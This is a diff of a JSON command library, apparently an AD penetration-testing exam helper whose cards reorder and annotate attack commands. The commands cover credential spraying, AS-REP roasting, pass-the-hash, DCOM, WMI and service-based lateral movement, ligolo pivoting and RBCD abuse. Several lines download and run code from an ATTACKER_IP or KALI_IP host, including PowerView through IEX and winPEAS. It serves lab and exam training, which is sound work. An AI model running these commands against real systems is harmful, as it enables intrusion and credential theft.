@@ -19228,14 +19228,14 @@
   ],
   "alternatives": [
    {
-    "cmd": "nmap -p88,135,139,389,445,464,636,3268,3389,5985 -sV -Pn $IP -oA scans/ad-ports-$IP",
-    "explanation": "A fast AD-only port check when you want to know which host is the DC before the full scan finishes",
-    "note": "A shortcut, not a replacement — it misses the non-standard ports that full -p- finds."
-   },
-   {
     "cmd": "nxc smb $SUBNET",
     "explanation": "Sweeps the whole /24 for SMB hosts",
     "note": "SCOPE WARNING: this reaches beyond your assigned IPs. Only run it if the exam or lab guide puts the subnet in scope."
+   },
+   {
+    "cmd": "nmap -p88,135,139,389,445,464,636,3268,3389,5985 -sV -Pn $IP -oA scans/ad-ports-$IP",
+    "explanation": "A fast AD-only port check when you want to know which host is the DC before the full scan finishes",
+    "note": "A shortcut, not a replacement — it misses the non-standard ports that full -p- finds."
    },
    {
     "cmd": "nmap -sn $SUBNET",
@@ -19531,8 +19531,12 @@
   ],
   "commands": [
    {
+    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local --continue-on-success",
+    "explanation": "Step one, every assigned host in one pass: [+] is where the credential logs in, (Pwn3d!) is where it is local admin. That one line decides which host the foothold goes on"
+   },
+   {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
-    "explanation": "Authenticates to this host — \"(Pwn3d!)\" means local admin here"
+    "explanation": "Step two, the host you picked: the same answer with shares, signing and OS for it alone"
    },
    {
     "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
@@ -19545,11 +19549,13 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "(Pwn3d!) on a host — go straight to credential dumping on it, then return here. Record it in Evidence."
+    "when": "(Pwn3d!) on a host - that is the foothold host. Record it in Evidence, then open its door on the next card.",
+    "next": "v4-ad-foothold"
    },
    {
     "set": "done_find",
-    "when": "Authentication recorded for every host, admin rights noted. Record it in Evidence, then: Credential dumping from compromised hosts."
+    "when": "Authentication recorded for every host, admin rights noted. Record it in Evidence, then pick the door on the host that answered.",
+    "next": "v4-ad-foothold"
    },
    {
     "set": "done_none",
@@ -19637,14 +19643,14 @@
     "explanation": "SSH said [+]: a shell on the Linux member, or on a Windows host with OpenSSH, as the domain user"
    },
    {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares",
-    "explanation": "No door opened: see what the user can still read over SMB, then work this host like a standalone - the web app and every service on it, default credentials first, then a public exploit. The Web Attacks and Service Exploitation tabs are in this group"
-   },
-   {
     "cmd": "type C:\\Users\\'<USER>'\\Desktop\\local.txt & whoami & hostname & ipconfig",
     "explanation": "In the interactive shell on the host: the flag first, then the proof lines the report needs - the flag is read on the host, never from Kali",
     "note": "local.txt is read in an interactive shell on the host; the three proof lines go in the screenshot with it",
     "env": "windows"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares",
+    "explanation": "No door opened: see what the user can still read over SMB, then work this host like a standalone - the web app and every service on it, default credentials first, then a public exploit. The Web Attacks and Service Exploitation tabs are in this group"
    },
    {
     "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
@@ -20018,11 +20024,6 @@
   ],
   "alternatives": [
    {
-    "cmd": "whoami /priv",
-    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
-    "env": "windows"
-   },
-   {
     "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
    },
@@ -20033,6 +20034,11 @@
    {
     "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
     "explanation": "DOMAIN user: AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200"
+   },
+   {
+    "cmd": "whoami /priv",
+    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
+    "env": "windows"
    },
    {
     "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
@@ -20271,12 +20277,20 @@
   ],
   "commands": [
    {
-    "cmd": "powershell -ep bypass\n. .\\PowerView.ps1",
-    "explanation": "Loads PowerView in the current session — everything below is a PowerView cmdlet"
+    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
+    "explanation": "Step one, on Kali: PowerView into the directory your web server serves (python3 -m http.server 80 in ~/evil)"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerView.ps1'); Get-DomainUser\"",
+    "explanation": "Step two, on the host: load it straight into memory from Kali and ask the first question in the same line"
    },
    {
     "cmd": "Get-DomainUser -Properties samaccountname,description | fl",
     "explanation": "User inventory with descriptions, read with your session token"
+   },
+   {
+    "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
+    "explanation": "CURRENT membership of Domain Admins — the honest check that adminCount cannot give you"
    }
   ],
   "expected": "PowerView loads with no output, then each cmdlet returns objects. An error about execution policy means the -ep bypass was dropped.",
@@ -20293,7 +20307,7 @@
    {
     "set": "done_none",
     "when": "Everything on this card was tried and the host gives nothing back. COMPLETE.",
-    "next": "v4-ad-14-localpriv"
+    "next": "v3-ade-5"
    },
    {
     "set": "review",
@@ -20303,20 +20317,12 @@
   "install": "PowerView ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 but must be transferred to the target. SharpView is a separate compiled .NET port and is not in Kali — download a release build yourself.",
   "alternatives": [
    {
-    "cmd": "cp /usr/share/windows-resources/powersploit/Recon/PowerView.ps1 ~/evil/",
-    "explanation": "Stages PowerView from the Kali copy into your transfer directory"
+    "cmd": "powershell -ep bypass\n. .\\PowerView.ps1",
+    "explanation": "Loads PowerView in the current session — everything below is a PowerView cmdlet"
    },
    {
     "cmd": "copy \\\\tsclient\\evil\\PowerView.ps1 .",
     "explanation": "Pulls it over the RDP share from inside the session"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/PowerView.ps1'); Get-DomainUser\"",
-    "explanation": "Runs PowerView from memory, never writing the file to disk — use when AV deletes it"
-   },
-   {
-    "cmd": "Get-DomainGroupMember 'Domain Admins' -Recurse",
-    "explanation": "CURRENT membership of Domain Admins — the honest check that adminCount cannot give you"
    },
    {
     "cmd": "Find-InterestingDomainAcl -ResolveGUIDs | ? {$_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner'}",
@@ -20723,7 +20729,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "A credential recovered from Group Policy — validate it and loop to step 13. Record it in Evidence, then: Conditional: Machine Account Quota."
+    "when": "A credential recovered from Group Policy - validate it, record it in Evidence, then spray it across the set.",
+    "next": "v3-ad-newcred-loop"
    },
    {
     "set": "done_none",
@@ -21077,7 +21084,29 @@
     "when": "Agent will not call back, or will not run - outbound to 11601 is filtered or the binary is wrong for the architecture. Try the SOCKS alternatives."
    }
   ],
-  "alternatives": [],
+  "alternatives": [
+   {
+    "cmd": "sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up",
+    "explanation": "Kali side, once: the tun interface the proxy will own"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://<KALI_IP>/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "explanation": "Get the agent onto the host from your web server; the mentors start it with: start C:\\Windows\\Temp\\agent.exe -connect <KALI_IP>:11601 -ignore-cert",
+    "env": "windows"
+   },
+   {
+    "cmd": "session",
+    "explanation": "In the ligolo-proxy console after the agent joins: pick the session, then `start`. Then on Kali: sudo ip route add '<INTERNAL_SUBNET>'/24 dev ligolo"
+   },
+   {
+    "cmd": "nmap -sT -Pn -p 21,22,80,88,135,139,389,443,445,1433,3389,5985,8080 '<INTERNAL_IP>' -oA scans/internal-'<INTERNAL_IP>'",
+    "explanation": "Through the route, no proxychains needed: -sT -Pn because SYN and ping do not cross the tunnel. rustscan.exe on the host is the fast alternative"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444",
+    "explanation": "In the proxy console: a reverse-shell listener on the pivot host so a payload on the internal box can call back to you"
+   }
+  ],
   "conditional": {
    "when": "you need to reach a subnet you cannot route to, and you hold access on a host that may sit on both"
   },
@@ -21223,7 +21252,7 @@
   "conditional": {
    "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
   },
-  "install": "The chisel package is in Kali, but you also need a chisel binary built for the target's OS and architecture - collect both before exam day. sshuttle may need installing separately.",
+  "install": "The chisel package is in Kali, but you also need a chisel binary built for the target's OS and architecture - collect both before exam day. sshuttle may need installing separately. chisel is NOT on this Kali: sudo apt install chisel (or the GitHub release, same binary for Kali and the Windows target). Ligolo-ng is installed and is the mentors' tool - use it first.",
   "priority": 9
  },
  {
@@ -21341,7 +21370,7 @@
   ],
   "commands": [
    {
-    "cmd": "Add the new credential to Loot, set it active, then re-run steps 4 → 9",
+    "cmd": "Add the new credential to Loot, set it active, then re-run 4 Find next host as that identity",
     "explanation": "Every command on every card refills with the new identity automatically"
    },
    {
@@ -21467,26 +21496,6 @@
   ],
   "alternatives": [
    {
-    "cmd": "sc \\\\\\\\<HOST> create svc binpath= \"cmd /c <CMD>\" start= auto && sc \\\\\\\\<HOST> start svc",
-    "explanation": "Remote service creation with nothing uploaded - the fallback when WinRM, WMI and DCOM are all refused. Note the space after each equals sign, and delete the service afterwards"
-   },
-   {
-    "cmd": "nxc smb $IP -u administrator -p '<PASS>' --local-auth --exec-method smbexec -X 'whoami'",
-    "explanation": "Command execution as SYSTEM with a local admin credential. -X runs PowerShell; --exec-method picks the transport when the default is blocked"
-   },
-   {
-    "cmd": "winrs -r:<HOST> -u:<USER> -p:<PASS> \"cmd /c hostname & whoami\"",
-    "explanation": "Built into Windows, no upload, no evil-winrm. Needs local admin or Remote Management Users"
-   },
-   {
-    "cmd": "wmic /node:<HOST> /user:<USER> /password:<PASS> process call create \"<CMD>\"",
-    "explanation": "WMI over RPC 135 as a local admin - the course lateral move when 5985 is closed"
-   },
-   {
-    "cmd": "powershell -c \"[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application.1','<HOST>')).Document.ActiveView.ExecuteShellCommand('cmd',$null,'/c <CMD>','7')\"",
-    "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked"
-   },
-   {
     "cmd": "evil-winrm -i $IP -u user -p 'password'",
     "explanation": "PowerShell shell over WinRM on 5985, in the user's own context",
     "note": "The one method that can work for a non-admin, if the account is in Remote Management Users. Usually the quietest option, so try it first."
@@ -21502,10 +21511,6 @@
     "note": "The one to try when psexec's dropped binary gets caught by AV."
    },
    {
-    "cmd": "impacket-atexec domain.local/user:password@$IP 'whoami'",
-    "explanation": "Run a single command via a scheduled task, when you want output rather than a session"
-   },
-   {
     "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local --reuse",
     "explanation": "nxc_plus sprays a looted credential across every host to find where it is reused",
     "note": "Needs nxc_plus installed, and it reaches hosts other than the one in -t. Keep it inside your scope."
@@ -21514,6 +21519,30 @@
     "cmd": "nxc_plus -t $IP -u user -H 'aad3b435:NTHASH'",
     "explanation": "nxc_plus pass-the-hash across every protocol at once",
     "note": "Needs nxc_plus installed. The aad3b435 field is the LM half; only the NT half matters."
+   },
+   {
+    "cmd": "impacket-atexec domain.local/user:password@$IP 'whoami'",
+    "explanation": "Run a single command via a scheduled task, when you want output rather than a session"
+   },
+   {
+    "cmd": "nxc smb $IP -u administrator -p '<PASS>' --local-auth --exec-method smbexec -X 'whoami'",
+    "explanation": "Command execution as SYSTEM with a local admin credential. -X runs PowerShell; --exec-method picks the transport when the default is blocked"
+   },
+   {
+    "cmd": "sc \\\\\\\\<HOST> create svc binpath= \"cmd /c <CMD>\" start= auto && sc \\\\\\\\<HOST> start svc",
+    "explanation": "Remote service creation with nothing uploaded - the fallback when WinRM, WMI and DCOM are all refused. Note the space after each equals sign, and delete the service afterwards"
+   },
+   {
+    "cmd": "winrs -r:<HOST> -u:<USER> -p:<PASS> \"cmd /c hostname & whoami\"",
+    "explanation": "Built into Windows, no upload, no evil-winrm. Needs local admin or Remote Management Users"
+   },
+   {
+    "cmd": "wmic /node:<HOST> /user:<USER> /password:<PASS> process call create \"<CMD>\"",
+    "explanation": "WMI over RPC 135 as a local admin - the course lateral move when 5985 is closed"
+   },
+   {
+    "cmd": "powershell -c \"[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application.1','<HOST>')).Document.ActiveView.ExecuteShellCommand('cmd',$null,'/c <CMD>','7')\"",
+    "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked"
    }
   ],
   "install": "nxc_plus (two alternatives) is not a stock Kali package - see its own card. Impacket, NetExec and evil-winrm are all stock.",
@@ -22120,16 +22149,22 @@
   "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules.",
   "commands": [
    {
-    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
-    "explanation": "For a hash out of a SAM dump — a LOCAL account. Set the hash as your active credential in Loot and the engine turns -p into -H for you"
+    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' Administrator@$IP",
+    "explanation": "The course form, with the LM half written out as zeros. A bare colon works too; both mean an empty LM half"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
+    "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
+    "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
    },
    {
     "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
     "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
    },
    {
-    "cmd": "impacket-psexec domain.local/user:password@$IP",
-    "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
+    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Crack the NT hash instead of passing it",
+    "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
    }
   ],
   "links": [
@@ -22205,22 +22240,16 @@
   ],
   "alternatives": [
    {
+    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
+    "explanation": "For a hash out of a SAM dump — a LOCAL account. Set the hash as your active credential in Loot and the engine turns -p into -H for you"
+   },
+   {
+    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
+   },
+   {
     "cmd": "smbclient \\\\\\\\\\\\\\\\$IP\\\\\\\\<SHARE> -U Administrator --pw-nt-hash '<NTHASH>'",
     "explanation": "smbclient takes the hash directly - no cracking, no impacket, when all you want is the share"
-   },
-   {
-    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' Administrator@$IP",
-    "explanation": "The course form, with the LM half written out as zeros. A bare colon works too; both mean an empty LM half"
-   },
-   {
-    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
-    "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
-    "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
-   },
-   {
-    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "Crack the NT hash instead of passing it",
-    "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
    }
   ],
   "conditional": {
@@ -22554,7 +22583,7 @@
   "conditional": {
    "when": "BloodHound (or a DACL read) shows an outbound GenericAll, GenericWrite, WriteDACL or WriteOwner edge from a principal you control to a user, group or computer"
   },
-  "install": "targetedKerberoast.py is not in Kali — clone it from https://github.com/ShutdownRepo/targetedKerberoast. net, rpcclient and impacket-dacledit are already installed.",
+  "install": "targetedKerberoast.py is not in Kali — clone it from https://github.com/ShutdownRepo/targetedKerberoast. net, rpcclient and impacket-dacledit are already installed. targetedKerberoast.py is NOT on this Kali; net rpc and impacket-dacledit are, and cover the exam cases (ForceChangePassword, GenericAll on a group).",
   "scope": "domain",
   "seeAlso": [
    {
@@ -22756,7 +22785,7 @@
   "conditional": {
    "when": "BloodHound shows a GenericAll, GenericWrite, WriteProperty or WriteDacl edge from a principal you control to a GPO, and that GPO is linked to an OU that actually contains a host you want. A writable GPO linked to nothing is worthless"
   },
-  "install": "Neither tool is installed. pyGPOAbuse: clone https://github.com/Hackndo/pyGPOAbuse. SharpGPOAbuse: get or build the binary from https://github.com/FSecureLABS/SharpGPOAbuse and transfer it to a Windows host.",
+  "install": "Neither tool is installed. pyGPOAbuse: clone https://github.com/Hackndo/pyGPOAbuse. SharpGPOAbuse: get or build the binary from https://github.com/FSecureLABS/SharpGPOAbuse and transfer it to a Windows host. pyGPOAbuse.py and SharpGPOAbuse.exe are NOT on this Kali - clone github.com/Hackndo/pyGPOAbuse before the exam if you want this route. The exam-likely GPO finding is a cpassword in SYSVOL (GPP card), not GPO editing.",
   "scope": "domain",
   "seeAlso": [
    {
@@ -22884,7 +22913,7 @@
     "explanation": "Create a computer account you know the password for. This is the principal you will delegate FROM, and it works because MachineAccountQuota defaults to 10 for ordinary users"
    },
    {
-    "cmd": "python3 rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP",
+    "cmd": "python3 /usr/share/doc/python3-impacket/examples/rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP",
     "explanation": "Write the delegation attribute on the target so your fake computer is allowed to act on behalf of others to it. TARGET$ is the victim computer — note the trailing dollar on both names"
    },
    {
@@ -23080,7 +23109,8 @@
    "when": "you hold GenericAll or GenericWrite over the target object AND the domain has a KDC capable of PKINIT — in practice a DC with a domain controller certificate, which means AD CS is deployed"
   },
   "scope": "domain",
-  "priority": 12
+  "priority": 12,
+  "install": "certipy-ad is installed; pywhisker.py is NOT - the certipy shadow auto line is the one to use."
  },
  {
   "id": "v3-ad-15b",
